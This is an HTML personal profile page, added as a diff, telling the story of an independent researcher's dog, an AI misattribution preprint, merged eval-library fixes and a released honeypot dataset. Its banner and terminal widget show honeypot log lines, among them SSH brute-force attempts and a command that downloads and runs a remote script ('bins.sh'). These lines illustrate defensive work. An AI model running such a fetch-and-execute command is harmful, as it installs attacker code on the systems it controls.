@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sunny Raghvendra Singh (@beartester34)</title>
+<meta name="description" content="Two months ago I had a sick dog and a lot of websites. Now my code is in the tool the UK AI Security Institute uses to test AI models. Here's how.">
+<link rel="canonical" href="https://beartester34.github.io/">
+<meta property="og:title" content="Sunny Raghvendra Singh (@beartester34)">
+<meta property="og:description" content="It started with my dog. A story in posts.">
+<meta property="og:image" content="https://beartester34.github.io/avatar.png">
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"Person","name":"Sunny Raghvendra Singh","alternateName":"beartester34","jobTitle":"Independent researcher, AI evaluation and blue-team security","address":{"@type":"PostalAddress","addressCountry":"IN"},"url":"https://beartester34.github.io/","sameAs":["https://github.com/beartester34","https://orcid.org/0009-0000-2794-9388","https://scholar.google.com/citations?user=VpPnlZ8AAAAJ","https://sunnyraghvendrasingh.medium.com/","https://sunny.firstlightdog.com/"]}
+</script>
+<style>
+:root{--bg:#0d1117;--card:#161b22;--line:#30363d;--fg:#e6edf3;--mute:#8b949e;--acc:#58a6ff;--ok:#3fb950;--banner:#1f6feb}
+@media (prefers-color-scheme:light){:root{--bg:#ffffff;--card:#f6f8fa;--line:#d0d7de;--fg:#1f2328;--mute:#59636e;--acc:#0969da;--ok:#1a7f37;--banner:#0969da}}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif}
+a{color:var(--acc);text-decoration:none}a:hover{text-decoration:underline}
+a:focus-visible{outline:2px solid var(--acc);outline-offset:2px;border-radius:4px}
+.col{max-width:600px;margin:0 auto;border-left:1px solid var(--line);border-right:1px solid var(--line);min-height:100vh}
+
+/* profile card */
+.banner{height:170px;overflow:hidden;background:#1546b8}.banner svg{display:block;width:100%;height:100%}
+.profile{padding:0 16px 14px;border-bottom:1px solid var(--line)}
+.top{display:flex;justify-content:space-between;align-items:flex-end;margin-top:-56px}
+.top img{width:112px;height:112px;border-radius:50%;border:4px solid var(--bg);object-fit:cover;background:var(--card)}
+.btn{display:inline-block;white-space:nowrap;border-radius:999px;padding:7px 16px;font-weight:700;font-size:.92rem;border:1px solid var(--line);color:var(--fg)}
+.btn:hover{text-decoration:none;background:var(--card)}
+.btn.main{background:var(--fg);color:var(--bg);border-color:var(--fg)}
+.btn.main:hover{opacity:.9;background:var(--fg)}
+.btns{display:flex;gap:8px;margin-bottom:4px}
+.name{font-size:1.3rem;font-weight:800;margin:12px 0 0;line-height:1.2}
+.handle{color:var(--mute)}
+.bio{margin:12px 0 10px}
+.meta{display:flex;flex-wrap:wrap;gap:4px 16px;color:var(--mute);font-size:.92rem}
+.open{color:var(--ok)}
+.links{display:flex;flex-wrap:wrap;gap:4px 16px;margin-top:8px;font-size:.92rem}
+
+.tabs{display:flex;border-bottom:1px solid var(--line)}
+.tabs span{flex:1;text-align:center;padding:14px 0 12px;font-weight:700;font-size:.95rem}
+.tabs span b{border-bottom:4px solid var(--acc);padding-bottom:11px}
+
+/* posts */
+.post{display:grid;grid-template-columns:44px 1fr;gap:12px;padding:12px 16px 0;position:relative}
+.post .av{position:relative}
+.post .av img{width:44px;height:44px;border-radius:50%;object-fit:cover;position:relative;z-index:1}
+.post.thread .av::after{content:"";position:absolute;left:21px;top:48px;bottom:-12px;width:2px;background:var(--line)}
+.body{padding-bottom:14px;border-bottom:1px solid var(--line);min-width:0}
+.post.thread .body{border-bottom:0}
+.pin{grid-column:2;color:var(--mute);font-size:.82rem;font-weight:700;margin-bottom:-6px}
+.who{font-size:.95rem}
+.who b{font-weight:700}
+.who span{color:var(--mute)}
+.text{margin:2px 0 0;white-space:pre-line}
+.text p{margin:0 0 .6em}
+.text p:last-child{margin-bottom:0}
+.lc{display:block;margin-top:10px;border:1px solid var(--line);border-radius:14px;padding:10px 14px;color:var(--fg)}
+.lc:hover{text-decoration:none;background:var(--card)}
+.lc small{display:block;color:var(--mute);font-size:.8rem}
+.lc strong{font-size:.95rem}
+.badge{display:inline-flex;align-items:center;gap:6px;margin-top:10px;background:#8957e5;color:#fff;border-radius:999px;padding:3px 12px;font-size:.82rem;font-weight:700}
+.end{padding:22px 16px 40px;text-align:center;color:var(--mute);font-size:.9rem}
+.end .btn{margin-top:10px}
+@media (max-width:620px){.col{border:0}.banner{height:130px}.top{margin-top:-44px}.top img{width:88px;height:88px}.btn{padding:6px 14px;font-size:.88rem}}
+.top img,.av img{font-size:0;color:transparent}
+.share{display:flex;gap:4px;margin-top:10px;margin-left:-8px}
+.share button,.share a{display:inline-flex;align-items:center;gap:6px;background:none;border:0;color:var(--mute);font:inherit;font-size:.82rem;padding:6px 8px;border-radius:999px;cursor:pointer;text-decoration:none}
+.share button:hover,.share a:hover{color:var(--acc);background:rgba(88,166,255,.1);text-decoration:none}
+.share svg{width:16px;height:16px;fill:none;stroke:currentColor;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+.post:target .body{background:rgba(88,166,255,.06)}
+
+/* tighter, X-like formatting */
+body{font-size:15px;line-height:1.45}
+.who{display:flex;align-items:baseline;gap:4px;white-space:nowrap;overflow:hidden;font-size:15px}
+.who b{overflow:hidden;text-overflow:ellipsis;flex:0 1 auto;min-width:0}
+.who span{flex:0 0 auto}
+.text{margin-top:2px}
+.text p{margin:0 0 .55em}
+.lc{margin-top:10px;padding:10px 14px}
+.lc strong{font-size:.93rem;line-height:1.35;display:block}
+.badge{margin-top:8px}
+.share{justify-content:space-between;max-width:330px;margin:8px 0 0 -8px;gap:0}
+.share a,.share button{padding:7px 8px}
+.share .lbl{position:absolute;width:1px;height:1px;overflow:hidden;clip:rect(0 0 0 0)}
+.share svg{width:18px;height:18px}
+.bio{line-height:1.4}
+.post{padding-top:12px}
+.body{padding-bottom:10px}
+.lc.hi strong{color:var(--acc)}
+.stack{display:grid;gap:10px;margin-top:6px}
+.grp{border-radius:16px;padding:12px;border:1px solid var(--line)}
+.grp.sec{background:linear-gradient(135deg,rgba(31,111,235,.22),rgba(31,111,235,.04))}
+.grp.ai{background:linear-gradient(135deg,rgba(137,87,229,.25),rgba(137,87,229,.04))}
+.grp.web{background:linear-gradient(135deg,rgba(63,185,80,.2),rgba(63,185,80,.03))}
+.gname{font-weight:800;font-size:.9rem;margin-bottom:8px}
+.tiles{display:flex;flex-wrap:wrap;gap:6px}
+.tiles span{display:inline-flex;align-items:center;gap:6px;background:var(--bg);border:1px solid var(--line);border-radius:10px;padding:5px 10px;font-size:.86rem;font-weight:600}
+.tiles i{font-style:normal;font-size:1rem;line-height:1}
+
+.stats{display:flex;flex-wrap:wrap;gap:4px 16px;margin-top:10px;font-size:.92rem;color:var(--mute)}
+.stats b{color:var(--fg)}
+.bt{color:var(--acc);font-weight:600}
+.banner svg{animation:drift 18s ease-in-out infinite alternate}
+@keyframes drift{from{transform:scale(1)}to{transform:scale(1.06) translateX(-8px)}}
+.post.pinned .body{position:relative}
+.post.pinned .text{background:linear-gradient(135deg,rgba(31,111,235,.18),rgba(137,87,229,.14));border:1px solid rgba(88,166,255,.35);border-radius:16px;padding:12px 14px;margin-top:6px;box-shadow:0 0 28px rgba(31,111,235,.18)}
+.catch{margin-top:10px;border:1px solid var(--line);border-radius:14px;overflow:hidden;font-size:.9rem}
+.catch .row{display:grid;grid-template-columns:auto 1fr auto;gap:10px;align-items:center;padding:9px 12px}
+.catch .bad{background:rgba(248,81,73,.12)}.catch .good{background:rgba(63,185,80,.12);border-top:1px solid var(--line)}
+.who2{font-size:.75rem;font-weight:700;color:var(--mute);white-space:nowrap}
+.catch .bad .mark{color:#f85149;font-weight:800}.catch .good .mark{color:var(--ok);font-weight:800}
+.pr{display:flex;align-items:center;gap:12px;margin-top:10px;border:1px solid var(--line);border-left:4px solid #8957e5;border-radius:12px;padding:10px 12px;color:var(--fg);background:linear-gradient(90deg,rgba(137,87,229,.12),transparent 70%)}
+.pr:hover{text-decoration:none;background:rgba(137,87,229,.18)}
+.pr .mg{width:20px;height:20px;color:#a371f7;flex:0 0 auto}
+.prt{flex:1;min-width:0}.prt small{display:block;color:var(--mute);font-size:.78rem;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.prt strong{font-size:.92rem}
+.pr em{font-style:normal;background:#8957e5;color:#fff;border-radius:999px;padding:2px 10px;font-size:.75rem;font-weight:700}
+.term{margin-top:10px;border-radius:12px;overflow:hidden;border:1px solid var(--line);background:#010409}
+.tbar{display:flex;align-items:center;gap:6px;padding:7px 10px;background:#161b22;color:#8b949e;font-size:.75rem}
+.tbar i{width:9px;height:9px;border-radius:50%;background:#f85149}.tbar i:nth-child(2){background:#d29922}.tbar i:nth-child(3){background:#3fb950}
+.tbar span{margin-left:6px}
+.term pre{margin:0;padding:10px 12px;color:#c9d1d9;font:12px/1.6 ui-monospace,SFMono-Regular,Menlo,monospace;white-space:pre-wrap;word-break:break-word}
+.term .r{color:#f85149}.term .y{color:#d29922}.term .g{color:#3fb950}
+.cur{display:inline-block;width:7px;height:13px;background:#3fb950;vertical-align:-2px;margin-left:4px;animation:bl 1s steps(1) infinite}
+@keyframes bl{50%{opacity:0}}
+.tiles img{display:block;width:16px;height:16px}
+.tiles span{transition:transform .15s}
+.tiles span:hover{transform:translateY(-2px)}
+@media (prefers-reduced-motion:reduce){.banner svg,.cur{animation:none}}
+</style>
+</head>
+<body>
+<main class="col">
+
+<section class="profile-wrap">
+  <div class="banner" aria-hidden="true">
+<svg viewBox="0 0 600 200" preserveAspectRatio="xMidYMid slice" xmlns="http://www.w3.org/2000/svg">
+  <defs>
+    <linearGradient id="g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#0b2a6b"/><stop offset=".55" stop-color="#1546b8"/><stop offset="1" stop-color="#1f6feb"/></linearGradient>
+    <pattern id="grid" width="24" height="24" patternUnits="userSpaceOnUse"><path d="M24 0H0V24" fill="none" stroke="#ffffff" stroke-opacity=".06"/></pattern>
+    <g id="paw" fill="#ffffff"><ellipse cx="0" cy="6" rx="6" ry="5"/><circle cx="-6" cy="-3" r="2.4"/><circle cx="-2" cy="-7" r="2.4"/><circle cx="3" cy="-7" r="2.4"/><circle cx="7" cy="-3" r="2.4"/></g>
+  </defs>
+  <rect width="600" height="200" fill="url(#g)"/>
+  <rect width="600" height="200" fill="url(#grid)"/>
+  <g font-family="ui-monospace,SFMono-Regular,Menlo,monospace" font-size="9.5" fill="#cfe0ff" fill-opacity=".28">
+    <text x="300" y="26">sshd: Failed password for root from 203.0.113.41 port 52114</text>
+    <text x="318" y="42">sshd: Invalid user admin from 198.51.100.7</text>
+    <text x="296" y="58">POST /wp-login.php 200 "log=admin&amp;pwd=123456"</text>
+    <text x="330" y="74">session: wget http://x/bins.sh; chmod +x; ./bins.sh</text>
+    <text x="306" y="90">sshd: Failed password for ubuntu from 192.0.2.88</text>
+    <text x="322" y="106">GET /.env 404</text>
+    <text x="300" y="122">honeypot: session recorded, 41 commands</text>
+  </g>
+  <g stroke="#9cc0ff" stroke-opacity=".35" stroke-width="1" fill="none">
+    <path d="M40 150 L110 118 L180 140 L250 96"/><path d="M110 118 L150 70 L250 96"/>
+  </g>
+  <g fill="#9cc0ff" fill-opacity=".7">
+    <circle cx="40" cy="150" r="3"/><circle cx="110" cy="118" r="3"/><circle cx="180" cy="140" r="3"/><circle cx="250" cy="96" r="4"/><circle cx="150" cy="70" r="3"/>
+  </g>
+  <g fill-opacity=".22">
+    <use href="#paw" transform="translate(400 172) rotate(70)"/>
+    <use href="#paw" transform="translate(440 156) rotate(70)"/>
+    <use href="#paw" transform="translate(480 174) rotate(70)"/>
+    <use href="#paw" transform="translate(520 158) rotate(70)"/>
+    <use href="#paw" transform="translate(560 176) rotate(70)"/>
+  </g>
+</svg>
+</div>
+  <div class="profile">
+    <div class="top">
+      <img src="avatar.png" class="avi" alt="Sunny with his Labrador Cooper">
+      <div class="btns">
+        <a class="btn" href="https://github.com/beartester34">GitHub</a>
+        <a class="btn main" href="https://sunny.firstlightdog.com/contact/">Get in touch</a>
+      </div>
+    </div>
+    <h1 class="name">Sunny Raghvendra Singh</h1>
+    <div class="handle">@beartester34</div>
+    <p class="bio">Independent researcher. AI evaluation and blue-team security. Cooper's dad. It all started with him.</p>
+    <div class="meta">
+      <span>India</span>
+      <span class="open">Open to remote work</span><span class="bt">🛡️ Blue team</span>
+    </div>
+    <div class="stats"><span><b>4</b> merged fixes</span><span><b>1</b> paper</span><span><b>1</b> open dataset</span><span><b>1</b> dog</span></div>
+    <div class="links">
+      <a href="https://scholar.google.com/citations?user=VpPnlZ8AAAAJ">Google Scholar</a>
+      <a href="https://orcid.org/0009-0000-2794-9388">ORCID</a>
+      <a href="https://sunnyraghvendrasingh.medium.com/">Medium</a>
+      <a href="https://github.com/beartester34/beartester34/blob/main/resume.json">CV</a>
+      <a href="https://github.com/beartester34/beartester34/blob/main/CONTRIBUTIONS.md">All contributions</a>
+    </div>
+  </div>
+</section>
+
+<div class="tabs"><span><b>Posts</b></span></div>
+
+<!-- pinned -->
+<article class="post pinned">
+  <div class="pin">📌 Pinned</div>
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 2 Dec 2026</span></div>
+    <div class="text"><p>Two months ago I had a sick dog and a lot of websites.</p><p>Today my code is inside the tool the UK AI Security Institute uses to test AI models.</p><p>I didn't plan any of it. Here's how it happened 🧵👇</p></div>
+  </div>
+</article>
+
+<!-- thread, in story order -->
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · Oct 2026</span></div>
+    <div class="text"><p>October. The vet said Cooper, my Labrador, has diabetes.</p><p>I went home and read everything I could find. Half of it scared me. The other half told me nothing I could use at 2am with a dog who won't eat.</p></div>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · Nov 2026</span></div>
+    <div class="text"><p>So I started writing down what we learned. Insulin, food, the bad nights.</p><p>It turned into a site. Free, no ads. People for Animals ended up publishing one of my guides.</p></div>
+    <a class="lc" href="https://firstlightdog.com/"><small>firstlightdog.com</small><strong>First Light Dog: a guide for owners of diabetic dogs</strong></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · Nov 2026</span></div>
+    <div class="text"><p>To write it, I read what other owners were going through. Way too much for one person, so I had AI read it with me.</p><p>Then I caught it. It said one owner did something. It was a different person in the thread.</p><p>Wrong, and completely sure of itself.</p></div>
+    <div class="catch"><div class="row bad"><span class="who2">AI said</span><span>"Owner A switched the food."</span><span class="mark">✗</span></div><div class="row good"><span class="who2">Thread said</span><span>Owner B did. Owner A only asked.</span><span class="mark">✓</span></div></div>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · Nov 2026</span></div>
+    <div class="text"><p>I couldn't let it go. How often does this happen?</p><p>I tested it properly and wrote it up. My first paper. I'm not an academic. I just needed to know.</p></div>
+    <a class="lc" href="https://doi.org/10.5281/zenodo.24439010"><small>zenodo.org · preprint</small><strong>Who reported what? Testing a language model on dog owners' posts</strong></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 25 Nov 2026</span></div>
+    <div class="text"><p>That left a bigger question. If the AI gets it wrong, who checks the AI?</p><p>There are tools for that. Libraries whose whole job is grading AI answers.</p><p>So I opened them up. Some of the graders were wrong too.</p></div>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 30 Nov 2026</span></div>
+    <div class="text"><p>First fix merged. A grader in Comet's Opik was misreading the judge's reasons.</p><p>Small fix. Big day for me.</p></div>
+    <a class="pr" href="https://github.com/comet-ml/opik/pull/9777"><svg class="mg" viewBox="0 0 16 16"><path fill="currentColor" d="M5 3.25a.75.75 0 1 1-1.5 0 .75.75 0 0 1 1.5 0Zm0 2.122a2.25 2.25 0 1 0-1.5 0v5.256a2.25 2.25 0 1 0 1.5 0V8.8c.66.48 1.47.75 2.25.75h2.13a2.25 2.25 0 1 0 0-1.5H7.75c-1.18 0-2.25-.97-2.25-2.25v-.428ZM4.25 12a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Zm7.5-3.75a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Z"/></svg><span class="prt"><small>comet-ml/opik</small><strong>Pull request #9777</strong></span><em>Merged</em></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 1 Dec 2026</span></div>
+    <div class="text"><p>Then the big one.</p><p>Inspect is what the UK AI Security Institute uses to test AI models. One of its graders read "cannot determine" as a correct answer.</p><p>My fix is in.</p></div>
+    <a class="pr" href="https://github.com/UKGovernmentBEIS/inspect_ai/pull/6834"><svg class="mg" viewBox="0 0 16 16"><path fill="currentColor" d="M5 3.25a.75.75 0 1 1-1.5 0 .75.75 0 0 1 1.5 0Zm0 2.122a2.25 2.25 0 1 0-1.5 0v5.256a2.25 2.25 0 1 0 1.5 0V8.8c.66.48 1.47.75 2.25.75h2.13a2.25 2.25 0 1 0 0-1.5H7.75c-1.18 0-2.25-.97-2.25-2.25v-.428ZM4.25 12a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Zm7.5-3.75a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Z"/></svg><span class="prt"><small>UKGovernmentBEIS/inspect_ai</small><strong>Pull request #6834</strong></span><em>Merged</em></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 1 Dec 2026</span></div>
+    <div class="text"><p>Same day, two more went in.</p></div>
+    <a class="pr" href="https://github.com/comet-ml/opik/pull/9890"><svg class="mg" viewBox="0 0 16 16"><path fill="currentColor" d="M5 3.25a.75.75 0 1 1-1.5 0 .75.75 0 0 1 1.5 0Zm0 2.122a2.25 2.25 0 1 0-1.5 0v5.256a2.25 2.25 0 1 0 1.5 0V8.8c.66.48 1.47.75 2.25.75h2.13a2.25 2.25 0 1 0 0-1.5H7.75c-1.18 0-2.25-.97-2.25-2.25v-.428ZM4.25 12a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Zm7.5-3.75a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Z"/></svg><span class="prt"><small>comet-ml/opik</small><strong>Pull request #9890: Azure streaming fix</strong></span><em>Merged</em></a>
+    <a class="pr" href="https://github.com/BunnyWay/terraform-provider-bunnynet/pull/108"><svg class="mg" viewBox="0 0 16 16"><path fill="currentColor" d="M5 3.25a.75.75 0 1 1-1.5 0 .75.75 0 0 1 1.5 0Zm0 2.122a2.25 2.25 0 1 0-1.5 0v5.256a2.25 2.25 0 1 0 1.5 0V8.8c.66.48 1.47.75 2.25.75h2.13a2.25 2.25 0 1 0 0-1.5H7.75c-1.18 0-2.25-.97-2.25-2.25v-.428ZM4.25 12a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Zm7.5-3.75a.75.75 0 1 0 0 1.5.75.75 0 0 0 0-1.5Z"/></svg><span class="prt"><small>BunnyWay/terraform-provider-bunnynet</small><strong>Pull request #108</strong></span><em>Merged</em></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 1 Dec 2026</span></div>
+    <div class="text"><p>Meanwhile, on my own servers.</p><p>For a year I've run a honeypot just to see who comes knocking. They never stop. SSH brute force, WordPress logins, credential stuffing, malware drops.</p><p>I'd never shared any of it. Now it's all out, free for anyone defending a server.</p></div>
+    <div class="term"><div class="tbar"><i></i><i></i><i></i><span>honeypot · live</span></div><pre><b class="r">✗</b> Failed password for root from 203.0.113.41
+<b class="r">✗</b> Invalid user admin from 198.51.100.7
+<b class="y">!</b> POST /wp-login.php  pwd=123456
+<b class="y">!</b> wget http://x/bins.sh; chmod +x bins.sh
+<b class="g">●</b> session recorded, 41 commands<span class="cur"></span></pre></div>
+    <a class="lc" href="https://doi.org/10.5281/zenodo.24705488"><small>zenodo.org · dataset</small><strong>Bear Builds Honeynet v1.0.0</strong></a>
+    <a class="lc" href="https://huggingface.co/datasets/firstlightdog/bearbuilds-honeynet"><small>huggingface.co · dataset</small><strong>firstlightdog/bearbuilds-honeynet</strong></a>
+    <a class="lc" href="https://github.com/beartester34/bearbuilds-honeynet"><small>github.com · repo</small><strong>beartester34/bearbuilds-honeynet</strong></a>
+  </div>
+</article>
+
+<article class="post thread">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · Dec 2026</span></div>
+    <div class="text"><p>So when I find a security hole in someone's code now, I don't post it.</p><p>I tell them privately and give them 90 days to fix it.</p><p>That's the side I want to be on. Blue team.</p></div>
+  </div>
+</article>
+
+<article class="post">
+  <div class="av"><img src="avatar.png" class="avi" alt=""></div>
+  <div class="body">
+    <div class="who"><b>Sunny</b> <span>@beartester34 · 2 Dec 2026</span></div>
+    <div class="text"><p>That's where I am. Still hunting, still learning.</p><p>What I work with:</p></div>
+    <div class="stack"><div class="grp sec"><div class="gname">Servers & security</div><div class="tiles"><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/linux" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🐧'))"></i>Linux servers</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/docker" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🐳'))"></i>Docker</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/cloudflare" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('☁️'))"></i>Cloudflare Workers, R2, Pages</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/oracle" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🏛️'))"></i>Oracle Cloud</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/caddy" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🔒'))"></i>Caddy</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/netdata" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('📈'))"></i>Netdata</span><span><i aria-hidden="true">🍯</i>Honeypots</span><span><i aria-hidden="true">🦠</i>VirusTotal</span><span><i aria-hidden="true">🐚</i>Bash</span></div></div><div class="grp ai"><div class="gname">AI</div><div class="tiles"><span><i aria-hidden="true">🧠</i>LLM APIs</span><span><i aria-hidden="true">⚖️</i>LLM-as-judge evals</span><span><i aria-hidden="true">🔌</i>MCP servers</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/huggingface" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🤗'))"></i>Hugging Face</span></div></div><div class="grp web"><div class="gname">Web & data</div><div class="tiles"><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/python" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🐍'))"></i>Python</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/astro" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('🚀'))"></i>Astro</span><span><i aria-hidden="true">🕷️</i>Crawlers</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/upstash" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('⚡'))"></i>Upstash</span><span><i aria-hidden="true"><img src="https://cdn.simpleicons.org/zenodo" alt="" width="16" height="16" onerror="this.replaceWith(document.createTextNode('📚'))"></i>Zenodo</span><span><i aria-hidden="true">🔎</i>Technical SEO</span><span><i aria-hidden="true">🐙</i>GitHub</span><span><i aria-hidden="true">🎬</i>Remotion</span></div></div></div>
+    <a class="lc hi" href="https://sunny.firstlightdog.com/contact/"><small>sunny.firstlightdog.com</small><strong>Want to just say hi? 👋</strong></a>
+  </div>
+</article>
+
+<div class="end">
+  You're all caught up.<br>
+  <a class="btn main" href="https://sunny.firstlightdog.com/contact/">Get in touch</a>
+</div>
+
+</main>
+<script>
+document.querySelectorAll('img.avi').forEach(function(i){i.onerror=function(){i.onerror=null;i.src="data:image/svg+xml,"+encodeURIComponent('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100"><rect width="100" height="100" fill="#1f6feb"/><text x="50" y="64" font-family="Arial" font-size="44" font-weight="700" fill="white" text-anchor="middle">S</text></svg>')};if(i.complete&&!i.naturalWidth)i.onerror()});
+(function(){
+  var base=location.origin+location.pathname;
+  var ic={
+    x:'<svg viewBox="0 0 24 24" style="fill:currentColor;stroke:none"><path d="M17.8 3h3.1l-6.8 7.7L22 21h-6.2l-4.9-6.4L5.3 21H2.2l7.2-8.3L2 3h6.4l4.4 5.8zm-1.1 16.2h1.7L7.4 4.7H5.6z"/></svg>',
+    wa:'<svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 0 1-13.4 7.8L3 21l1.3-4.4A9 9 0 1 1 21 12z"/></svg>',
+    li:'<svg viewBox="0 0 24 24"><rect x="3" y="3" width="18" height="18" rx="3"/><path d="M8 10v7M8 7v.01M12 17v-4a2 2 0 0 1 4 0v4M12 10v7"/></svg>',
+    ln:'<svg viewBox="0 0 24 24"><path d="M10 14a4 4 0 0 0 5.7 0l3-3a4 4 0 0 0-5.7-5.7l-1 1"/><path d="M14 10a4 4 0 0 0-5.7 0l-3 3a4 4 0 0 0 5.7 5.7l1-1"/></svg>',
+    sh:'<svg viewBox="0 0 24 24"><path d="M12 3v12M7 8l5-5 5 5"/><path d="M5 13v6a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2v-6"/></svg>'
+  };
+  document.querySelectorAll('article.post').forEach(function(a,i){
+    var id='post-'+(i+1); a.id=id;
+    var url=base+'#'+id;
+    var txt=(a.querySelector('.text p')||{}).textContent||document.title;
+    var bar=document.createElement('div'); bar.className='share';
+    var e=encodeURIComponent;
+    bar.innerHTML=
+      '<a href="https://x.com/intent/post?text='+e(txt)+'&url='+e(url)+'" target="_blank" rel="noopener" aria-label="Share on X">'+ic.x+'<span class="lbl">X</span></a>'+
+      '<a href="https://www.linkedin.com/sharing/share-offsite/?url='+e(url)+'" target="_blank" rel="noopener" aria-label="Share on LinkedIn">'+ic.li+'<span class="lbl">LinkedIn</span></a>'+
+      '<a href="https://wa.me/?text='+e(txt+' '+url)+'" target="_blank" rel="noopener" aria-label="Share on WhatsApp">'+ic.wa+'<span class="lbl">WhatsApp</span></a>'+
+      '<button type="button" class="copy" aria-label="Copy link to this post">'+ic.ln+'<span class="lbl">Copy link</span></button>'+
+      (navigator.share?'<button type="button" class="native" aria-label="Share">'+ic.sh+'<span class="lbl">Share</span></button>':'');
+    a.querySelector('.body').appendChild(bar);
+    bar.querySelector('.copy').onclick=function(){
+      var btn=this;
+      var done=function(){btn.style.color='var(--ok)';btn.setAttribute('aria-label','Link copied');setTimeout(function(){btn.style.color='';btn.setAttribute('aria-label','Copy link to this post')},1800)};
+      if(navigator.clipboard){navigator.clipboard.writeText(url).then(done,function(){prompt('Copy this link',url)})}else{prompt('Copy this link',url)}
+    };
+    var n=bar.querySelector('.native'); if(n) n.onclick=function(){navigator.share({title:document.title,text:txt,url:url}).catch(function(){})};
+  });
+})();
+</script>
+</body>
+</html>
